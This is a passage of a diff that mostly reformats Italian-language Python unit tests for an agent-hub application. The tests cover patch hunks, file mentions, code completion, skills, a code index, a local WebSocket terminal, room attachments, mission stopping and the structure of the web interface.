         text = "def f():\n    return 1\n\n\ndef g():\n    return 9\n"
-        diff = ("--- a.py\n+++ a.py (proposto)\n"
-                "@@ -1,3 +1,3 @@\n def f():\n-    return 1\n+    return 2\n"
-                "@@ -5,3 +5,3 @@\n def g():\n-    return 9\n+    return 10\n")
+        diff = (
+            "--- a.py\n+++ a.py (proposto)\n"
+            "@@ -1,3 +1,3 @@\n def f():\n-    return 1\n+    return 2\n"
+            "@@ -5,3 +5,3 @@\n def g():\n-    return 9\n+    return 10\n"
+        )
         hunks = selfedit.parse_hunks(diff)
         updated = selfedit.Editor.apply_selected(text, [hunks[0]])
         self.assertIn("return 2", updated)
-        self.assertIn("return 9", updated)       # il secondo hunk e' rimasto
+        self.assertIn("return 9", updated)  # il secondo hunk e' rimasto
         self.assertNotIn("return 10", updated)
 
     def test_a_stale_hunk_is_refused(self):
         text = "def f():\n    return 3\n"
-        diff = ("--- a.py\n+++ a.py (proposto)\n"
-                "@@ -1,3 +1,3 @@\n def f():\n-    return 1\n+    return 2\n")
+        diff = (
+            "--- a.py\n+++ a.py (proposto)\n"
+            "@@ -1,3 +1,3 @@\n def f():\n-    return 1\n+    return 2\n"
+        )
         hunks = selfedit.parse_hunks(diff)
         with self.assertRaises(selfedit.EditError):
             selfedit.Editor.apply_selected(text, hunks)
 
 
 # -------------------------------------------------- mention (@-file/simbolo)
+
 
 class TestMentions(unittest.TestCase):
     """I @-mentions di file e simboli si sciolgono in contesto per l'agente."""
@@ -6431,8 +7202,7 @@ class TestMentions(unittest.TestCase):
         self.index = code_index.CodeIndex()
 
     def test_file_mentions_resolve_to_content(self):
-        (self.root / "note.txt").write_text("prima riga\nseconda riga\n",
-                                            encoding="utf-8")
+        (self.root / "note.txt").write_text("prima riga\nseconda riga\n", encoding="utf-8")
         context = mentions.resolve("@file:note.txt", self.root, self.index)
         self.assertIn("FILE note.txt", context)
         self.assertIn("seconda riga", context)
@@ -6459,6 +7229,7 @@ class TestMentions(unittest.TestCase):
 
 # -------------------------------------------------- regole per-percorso
 
+
 class TestPerPathRules(unittest.TestCase):
     """Le regole scritte in una cartella valgono solo per quella cartella."""
 
@@ -6472,8 +7243,7 @@ class TestPerPathRules(unittest.TestCase):
 
     def test_rules_of_the_cited_directory_are_collected(self):
         (self.root / "agenthub").mkdir()
-        (self.root / "agenthub" / "regole.md").write_text("regola di agenthub\n",
-                                                           encoding="utf-8")
+        (self.root / "agenthub" / "regole.md").write_text("regola di agenthub\n", encoding="utf-8")
         out = rules.path_rules("@file:agenthub/hub.py", self.root)
         self.assertIn("REGOLE PER agenthub", out)
         self.assertIn("regola di agenthub", out)
@@ -6497,6 +7267,7 @@ class TestPerPathRules(unittest.TestCase):
 
 # -------------------------------------------------- completamento codice
 
+
 class TestCompletion(unittest.TestCase):
     """Il trigramma completa il codice, il FIM e' un di piu' che non blocca."""
 
@@ -6511,14 +7282,16 @@ class TestCompletion(unittest.TestCase):
     def test_local_suggestions_read_the_project_corpus(self):
         (self.root / "lib.py").write_text(
             "def apri_file(percorso):\n    with open(percorso) as f:\n        return f.read()\n",
-            encoding="utf-8")
+            encoding="utf-8",
+        )
         suggestions = completion.local_suggestions(self.root, "with open(", len("with open("))
         self.assertIn("percorso", suggestions)
 
     def test_complete_falls_back_to_local_without_credentials(self):
         store = _temp_store()
-        (self.root / "lib.py").write_text("def saluta(nome):\n    return 'ciao'\n",
-                                          encoding="utf-8")
+        (self.root / "lib.py").write_text(
+            "def saluta(nome):\n    return 'ciao'\n", encoding="utf-8"
+        )
         out = completion.complete(store, self.root, "def saluta(", len("def saluta("))
         self.assertIn("nome", out)
 
@@ -6531,6 +7304,7 @@ class TestCompletion(unittest.TestCase):
 
 
 # -------------------------------------------------- shell desktop (Qt)
+
 
 class TestDesktopShell(unittest.TestCase):
     """La shell desktop e' un di piu': si importa senza PySide6 e dice cosa manca."""
@@ -6547,6 +7321,7 @@ class TestDesktopShell(unittest.TestCase):
 
 # ------------------------------------------------------------- skill
 
+
 class TestSkills(unittest.TestCase):
     """Le procedure riusabili: parsing, elenco, scelta per rilevanza."""
 
@@ -6555,15 +7330,15 @@ class TestSkills(unittest.TestCase):
 
     def test_a_skill_is_parsed_from_its_markdown(self):
         skill = skills.parse_skill(
-            "---\nname: deploy\ndescription: come deployare\n---\n\nfai cosi\n")
+            "---\nname: deploy\ndescription: come deployare\n---\n\nfai cosi\n"
+        )
         self.assertEqual(skill["name"], "deploy")
         self.assertEqual(skill["body"], "fai cosi")
 
     def test_listing_brief_and_relevant_context(self):
         skills.save_skill("deploy", "come fare il deploy", "passi per deployare", self.root)
         skills.save_skill("ricette", "ricette di cucina", "impasta e cuoci", self.root)
-        self.assertEqual([s["name"] for s in skills.list_skills(self.root)],
-                         ["deploy", "ricette"])
+        self.assertEqual([s["name"] for s in skills.list_skills(self.root)], ["deploy", "ricette"])
         self.assertIn("deploy", skills.brief(self.root))
         ctx = skills.context_for("come deployare il progetto", root=self.root)
         self.assertIn("deploy", ctx)
@@ -6582,14 +7357,15 @@ class TestSkills(unittest.TestCase):
 
 # ------------------------------------------------------- indice del codice
 
+
 class TestCodeIndex(unittest.TestCase):
     """L'estrazione dei simboli e la ricerca, senza rete ne' parser."""
 
     def test_symbols_are_extracted_from_python(self):
-        symbols = code_index.extract_symbols("app.py", (
-            "import os, sys\n"
-            "def saluta(nome):\n    return 'ciao'\n"
-            "class Persona:\n    pass\n"))
+        symbols = code_index.extract_symbols(
+            "app.py",
+            ("import os, sys\ndef saluta(nome):\n    return 'ciao'\nclass Persona:\n    pass\n"),
+        )
         names = [(s["kind"], s["name"]) for s in symbols]
         self.assertIn(("import", "os"), names)
         self.assertIn(("import", "sys"), names)
@@ -6597,10 +7373,14 @@ class TestCodeIndex(unittest.TestCase):
         self.assertIn(("classe", "Persona"), names)
 
     def test_symbols_are_extracted_from_typescript(self):
-        symbols = code_index.extract_symbols("app.ts", (
-            "export function leggi(): void {}\n"
-            "export interface Voce { id: string }\n"
-            "export const LIMITE = 4\n"))
+        symbols = code_index.extract_symbols(
+            "app.ts",
+            (
+                "export function leggi(): void {}\n"
+                "export interface Voce { id: string }\n"
+                "export const LIMITE = 4\n"
+            ),
+        )
         names = [(s["kind"], s["name"]) for s in symbols]
         self.assertIn(("funzione", "leggi"), names)
         self.assertIn(("interfaccia", "Voce"), names)
@@ -6613,10 +7393,10 @@ class TestCodeIndex(unittest.TestCase):
         index = code_index.CodeIndex()
         index.index_file("lib.py", "def leggi_file(percorso):\n    pass\n")
         index.index_file("lib2.py", "def leggi_config():\n    pass\n")
-        self.assertEqual([d["name"] for d in index.definitions("leggi_file")],
-                         ["leggi_file"])
-        self.assertEqual(sorted(s["name"] for s in index.symbols("leggi")),
-                         ["leggi_config", "leggi_file"])
+        self.assertEqual([d["name"] for d in index.definitions("leggi_file")], ["leggi_file"])
+        self.assertEqual(
+            sorted(s["name"] for s in index.symbols("leggi")), ["leggi_config", "leggi_file"]
+        )
         self.assertEqual(len(index), 2)
 
     def test_forgetting_a_file_removes_its_symbols(self):
@@ -6640,7 +7420,8 @@ class TestCodeIndex(unittest.TestCase):
 class TestCodeHttp(ServerCase):
     def test_the_code_index_is_queryable_over_http(self):
         self.server_module.HUB.code_index.index_file(
-            "main.py", "def saluta():\n    return 'ciao'\n")
+            "main.py", "def saluta():\n    return 'ciao'\n"
+        )
         status, body = self.call("GET", "/api/code/definitions?q=saluta")
         self.assertEqual(status, 200)
         self.assertEqual([d["name"] for d in body["definitions"]], ["saluta"])
@@ -6649,8 +7430,7 @@ class TestCodeHttp(ServerCase):
         self.assertTrue(any(r["name"] == "saluta" for r in body["results"]))
 
     def test_mentions_are_queryable_over_http(self):
-        self.server_module.HUB.code_index.index_file(
-            "main.py", "def avvia():\n    pass\n")
+        self.server_module.HUB.code_index.index_file("main.py", "def avvia():\n    pass\n")
         status, body = self.call("GET", "/api/mentions?q=avvia")
         self.assertEqual(status, 200)
         self.assertTrue(any(s["name"] == "avvia" for s in body["symbols"]))
@@ -6659,13 +7439,19 @@ class TestCodeHttp(ServerCase):
         folder = tempfile.mkdtemp()
         Path(folder, "mod.py").write_text(
             "def apri_file(percorso):\n    with open(percorso) as f:\n        return f.read()\n",
-            encoding="utf-8")
+            encoding="utf-8",
+        )
         self.call("POST", "/api/settings", {"key": "cartella_progetto", "value": folder})
         try:
-            status, body = self.call("POST", "/api/complete",
-                                     {"path": "mod.py",
-                                      "text": "def apri_file(percorso):\n    with open(",
-                                      "cursor": len("def apri_file(percorso):\n    with open(")})
+            status, body = self.call(
+                "POST",
+                "/api/complete",
+                {
+                    "path": "mod.py",
+                    "text": "def apri_file(percorso):\n    with open(",
+                    "cursor": len("def apri_file(percorso):\n    with open("),
+                },
+            )
             self.assertEqual(status, 200)
             self.assertIsInstance(body["suggestions"], list)
         finally:
@@ -6673,6 +7459,7 @@ class TestCodeHttp(ServerCase):
 
 
 # ------------------------------------------------------- terminale (agente)
+
 
 class TestTerminalAgent(HubCase):
     """Il terminale come strumento dell'agente: parsing, permesso, esecuzione."""
@@ -6730,12 +7517,14 @@ class TestTerminalHttp(ServerCase):
     def _open(self, path):
         sock = socket.create_connection(("127.0.0.1", self.port), timeout=10)
         key = base64.b64encode(os.urandom(16)).decode("ascii")
-        request = (f"GET {path} HTTP/1.1\r\n"
-                   f"Host: 127.0.0.1:{self.port}\r\n"
-                   "Upgrade: websocket\r\n"
-                   "Connection: Upgrade\r\n"
-                   f"Sec-WebSocket-Key: {key}\r\n"
-                   "Sec-WebSocket-Version: 13\r\n\r\n")
+        request = (
+            f"GET {path} HTTP/1.1\r\n"
+            f"Host: 127.0.0.1:{self.port}\r\n"
+            "Upgrade: websocket\r\n"
+            "Connection: Upgrade\r\n"
+            f"Sec-WebSocket-Key: {key}\r\n"
+            "Sec-WebSocket-Version: 13\r\n\r\n"
+        )
         sock.sendall(request.encode("utf-8"))
         response = b""
         while b"\r\n\r\n" not in response:
@@ -6766,8 +7555,7 @@ class TestTerminalHttp(ServerCase):
         return header + mask + masked
 
     def test_the_handshake_answers_with_the_accept_key(self):
-        sock, status, headers, key = self._open(
-            "/terminal?token=" + self.server_module.TOKEN)
+        sock, status, headers, key = self._open("/terminal?token=" + self.server_module.TOKEN)
         self.assertIn("101", status)
         self.assertEqual(headers.get("sec-websocket-accept"), ws.accept_key(key))
         sock.sendall(self._client_frame(ws.OP_CLOSE))
@@ -6784,17 +7572,19 @@ class TestTerminalHttp(ServerCase):
         sock.close()
 
     def test_the_vendored_assets_are_served(self):
-        for asset, marker in (("/vendor/xterm/xterm.js", b"Terminal"),
-                              ("/vendor/codemirror/cm6.bundle.js", b"languageFor")):
+        for asset, marker in (
+            ("/vendor/xterm/xterm.js", b"Terminal"),
+            ("/vendor/codemirror/cm6.bundle.js", b"languageFor"),
+        ):
             url = f"http://127.0.0.1:{self.port}{asset}"
             with urllib.request.urlopen(url, timeout=10) as response:
                 self.assertEqual(response.status, 200)
-                self.assertEqual(response.headers["Content-Type"].split(";")[0],
-                                 "text/javascript")
+                self.assertEqual(response.headers["Content-Type"].split(";")[0], "text/javascript")
                 self.assertIn(marker, response.read())
 
 
 # --------------------------------------------- correzioni dalla mappa (1.13.1)
+
 
 class TestRoomAttachments(HubCase):
     """Un file mandato in una stanza arriva a chi parla, come in chat privata."""
@@ -6808,8 +7598,11 @@ class TestRoomAttachments(HubCase):
         picture.write_bytes(b"\x89PNG\r\n\x1a\n finto")
 
         def attach(message_id):
-            return [self.store.add_attachment(message_id, "bozza.png", "image/png",
-                                              picture.stat().st_size, str(picture))]
+            return [
+                self.store.add_attachment(
+                    message_id, "bozza.png", "image/png", picture.stat().st_size, str(picture)
+                )
+            ]
 
         said_now = self.hub.room_say(room["id"], "guardate qui", attach)
         self.assertTrue(said_now.get("ok"))
@@ -6819,8 +7612,10 @@ class TestRoomAttachments(HubCase):
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
         blocks = fake.calls[0]["messages"][-1]["content"]
         self.assertEqual(sum(1 for b in blocks if b.get("image")), 1)
-        self.assertTrue(said(fake.calls[0]["messages"][-1]).rstrip().endswith(
-            "Scrivi il tuo intervento."), "la richiesta di parlare resta in fondo")
+        self.assertTrue(
+            said(fake.calls[0]["messages"][-1]).rstrip().endswith("Scrivi il tuo intervento."),
+            "la richiesta di parlare resta in fondo",
+        )
 
     def test_a_room_without_attachments_keeps_its_old_prompt(self):
         fake = self.install(FakeProvider())
@@ -6830,8 +7625,7 @@ class TestRoomAttachments(HubCase):
         self.hub.room_say(room["id"], "ciao")
         self.hub.room_turn(room["id"])
         self.assertTrue(_wait_for(lambda: len(fake.calls) == 1))
-        self.assertNotIn("Allegati dell'ultimo messaggio",
-                         said(fake.calls[0]["messages"][-1]))
+        self.assertNotIn("Allegati dell'ultimo messaggio", said(fake.calls[0]["messages"][-1]))
 
 
 class _BossThatWaits:
@@ -6841,8 +7635,16 @@ class _BossThatWaits:
         self.started = threading.Event()
         self.turns = 0
 
-    def __call__(self, agent, secret, system, messages, on_chunk,
-                 cancelled=lambda: False, register=lambda _p: None):
+    def __call__(
+        self,
+        agent,
+        secret,
+        system,
+        messages,
+        on_chunk,
+        cancelled=lambda: False,
+        register=lambda _p: None,
+    ):
         self.turns += 1
         self.started.set()
         deadline = time.time() + 10
@@ -6853,17 +7655,20 @@ class _BossThatWaits:
 
 
 class TestMissionStop(MissionCase):
-
     def test_a_running_mission_stops_at_once_and_says_why(self):
         boss = self.install(_BossThatWaits())
-        started = mission_module.start(self.store, self.hub, self.events.append,
-                                       self.boss_agent(), "lavoro lungo",
-                                       mission_module.Limits(max_rounds=5))
+        started = mission_module.start(
+            self.store,
+            self.hub,
+            self.events.append,
+            self.boss_agent(),
+            "lavoro lungo",
+            mission_module.Limits(max_rounds=5),
+        )
         mission_id = started["missionId"]
         self.assertTrue(boss.started.wait(5))
         self.assertIn(mission_id, mission_module.running())
-        self.assertEqual(mission_module.stop(self.hub, mission_id),
-                         {"stopped": mission_id})
+        self.assertEqual(mission_module.stop(self.hub, mission_id), {"stopped": mission_id})
         self.assertTrue(_wait_for(lambda: mission_id not in mission_module.running()))
         self.assertEqual(boss.turns, 1, "dopo il fermo il capo non fa altre mosse")
         texts = [m["text"] for m in self.store.messages("mission:" + mission_id)]
@@ -6888,10 +7693,14 @@ class TestMapFixesHttp(ServerCase):
         room = self.server_module.STORE.add_room("Allegati")
         self.server_module.STORE.set_room_members(room["id"], [agent["id"]])
         data = base64.b64encode(b"verbale della riunione").decode("ascii")
-        status, body = self.call("POST", f"/api/rooms/{room['id']}/say",
-                                 {"text": "", "attachments": [
-                                     {"name": "verbale.txt", "mime": "text/plain",
-                                      "data": data}]})
+        status, body = self.call(
+            "POST",
+            f"/api/rooms/{room['id']}/say",
+            {
+                "text": "",
+                "attachments": [{"name": "verbale.txt", "mime": "text/plain", "data": data}],
+            },
+        )
         self.assertEqual(status, 200, body)
         _, listed = self.call("GET", "/api/messages?thread=room:" + room["id"])
         last = listed["messages"][-1]
@@ -6912,8 +7721,9 @@ class TestMapFixesHttp(ServerCase):
 class TestMapFixesPage(unittest.TestCase):
     """I difetti trovati con la mappa dell'interfaccia non devono tornare."""
 
-    page = (Path(__file__).resolve().parent.parent / "agenthub" / "web"
-            / "index.html").read_text(encoding="utf-8")
+    page = (Path(__file__).resolve().parent.parent / "agenthub" / "web" / "index.html").read_text(
+        encoding="utf-8"
+    )
 
     def test_a_mission_has_its_own_pane_with_stop_and_resume(self):
         self.assertIn("function renderMissionPane(", self.page)
@@ -6945,19 +7755,20 @@ class TestMapFixesPage(unittest.TestCase):
         self.assertIn("/api/workflows/runs/' + id + '/stop'", self.page)
 
     def test_memory_pane_has_no_leftover_handlers(self):
-        memory = self.page.split("async function renderMemory(a)", 1)[1].split(
-            "\nfunction ", 1)[0]
+        memory = self.page.split("async function renderMemory(a)", 1)[1].split("\nfunction ", 1)[0]
         self.assertNotIn("saveConnectors", memory)
         self.assertNotIn("saveShell", memory)
 
 
 # ------------------------------------------------------------ guscio (shell)
 
+
 class TestShellBase(unittest.TestCase):
     """Legge index.html e ne verifica la struttura del guscio."""
 
-    page = (Path(__file__).resolve().parent.parent / "agenthub" / "web"
-            / "index.html").read_text(encoding="utf-8")
+    page = (Path(__file__).resolve().parent.parent / "agenthub" / "web" / "index.html").read_text(
+        encoding="utf-8"
+    )
 
 
 class TestShellStructure(TestShellBase):
@@ -6990,19 +7801,59 @@ class TestShellStructure(TestShellBase):
 class TestShellCoversOldButtons(TestShellBase):
     """I 19 pulsanti della vecchia griglia e le 11 schede restano raggiungibili."""
 
-    OLD_BUTTONS = ("agentForm", "roomForm", "missionForm", "keyForm", "apiKeysPanel",
-                   "exportPanel", "serversPanel", "filesPanel", "terminalPanel",
-                   "cercaPanel", "codeSearchPanel", "comparePanel", "orariPanel",
-                   "modelsPanel", "costsPanel", "observabilityPanel",
-                   "knowledgePanel", "workflowsPanel", "controlPanel")
+    OLD_BUTTONS = (
+        "agentForm",
+        "roomForm",
+        "missionForm",
+        "keyForm",
+        "apiKeysPanel",
+        "exportPanel",
+        "serversPanel",
+        "filesPanel",
+        "terminalPanel",
+        "cercaPanel",
+        "codeSearchPanel",
+        "comparePanel",
+        "orariPanel",
+        "modelsPanel",
+        "costsPanel",
+        "observabilityPanel",
+        "knowledgePanel",
+        "workflowsPanel",
+        "controlPanel",
+    )
 
     TODAY_NAMES = (
-        "+ agente", "+ stanza", "+ missione", "chiavi", "chiavi api", "esporta",
-        "connettori", "file", "terminale", "cerca", "cerca codice", "confronto",
-        "orari", "modelli", "costi e consumi", "osservabilita' · tracciato",
-        "conoscenza", "flussi di lavoro", "pannello", "generale", "agenti",
-        "limiti", "registro", "firmato", "codice", "materiale", "valutazione",
-        "tracce", "metrica", "utenti",
+        "+ agente",
+        "+ stanza",
+        "+ missione",
+        "chiavi",
+        "chiavi api",
+        "esporta",
+        "connettori",
+        "file",
+        "terminale",
+        "cerca",
+        "cerca codice",
+        "confronto",
+        "orari",
+        "modelli",
+        "costi e consumi",
+        "osservabilita' · tracciato",
+        "conoscenza",
+        "flussi di lavoro",
+        "pannello",
+        "generale",
+        "agenti",
+        "limiti",
+        "registro",
+        "firmato",
+        "codice",
+        "materiale",
+        "valutazione",
+        "tracce",
+        "metrica",
+        "utenti",
     )
 
     def test_every_old_button_is_wired_somewhere(self):
@@ -7024,11 +7875,27 @@ class TestShellNoDanglingBindings(TestShellBase):
     """Nessun $('X').onclick punta a un elemento che non esiste piu'."""
 
     def test_no_binding_references_a_removed_grid_button(self):
-        for gone in ("newAgent", "newRoom", "newMission", "newKey", "showApiKeys",
-                     "showExport", "showServers", "showFiles", "showTerminal",
-                     "showSearch", "showCodeSearch", "showCompare", "showOrari",
-                     "showModels", "showCosts", "showObs", "showKnowledge",
-                     "showFlows", "openPanel"):
+        for gone in (
+            "newAgent",
+            "newRoom",
+            "newMission",
+            "newKey",
+            "showApiKeys",
+            "showExport",
+            "showServers",
+            "showFiles",
+            "showTerminal",
+            "showSearch",
+            "showCodeSearch",
+            "showCompare",
+            "showOrari",
+            "showModels",
+            "showCosts",
+            "showObs",
+            "showKnowledge",
+            "showFlows",
+            "openPanel",
+        ):
             self.assertNotIn(f"$('{gone}').onclick", self.page)
 
 
@@ -7036,10 +7903,26 @@ class TestShellKeepsIds(TestShellBase):
     """Gli id che il resto del programma tocca restano nel markup."""
 
     def test_required_ids_survive(self):
-        for ident in ("side", "thread", "msg", "pane", "chatHead", "codaConti",
-                      "codaLista", "codaNuovo", "codaPulisci", "codaRiduci",
-                      "modal", "sheet", "avvisi", "totals", "expertToggle",
-                      "ssoBtn", "stopBtn", "sendBtn"):
+        for ident in (
+            "side",
+            "thread",
+            "msg",
+            "pane",
+            "chatHead",
+            "codaConti",
+            "codaLista",
+            "codaNuovo",
+            "codaPulisci",
+            "codaRiduci",
+            "modal",
+            "sheet",
+            "avvisi",
+            "totals",
+            "expertToggle",
+            "ssoBtn",
+            "stopBtn",
+            "sendBtn",
+        ):
             self.assertIn(f'id="{ident}"', self.page, f"manca id={ident}")
 
 
@@ -7047,8 +7930,9 @@ class TestShellCrlf(TestShellBase):
     """Il file resta CRLF: nessun \\n senza \\r davanti."""
 
     def test_no_bare_newlines(self):
-        raw = (Path(__file__).resolve().parent.parent / "agenthub" / "web"
-               / "index.html").read_bytes()
+        raw = (
+            Path(__file__).resolve().parent.parent / "agenthub" / "web" / "index.html"
+        ).read_bytes()
         bare = re.findall(rb"(?<!\r)\n", raw)
         self.assertEqual(bare, [], "index.html contiene fine riga miste")
 
@@ -7058,6 +7942,7 @@ class TestSnapshotVersion(ServerCase):
 
     def test_state_carries_the_version(self):
         import agenthub
+
         status, body = self.call("GET", "/api/state")
         self.assertEqual(status, 200)
         self.assertEqual(body.get("version"), agenthub.__version__)
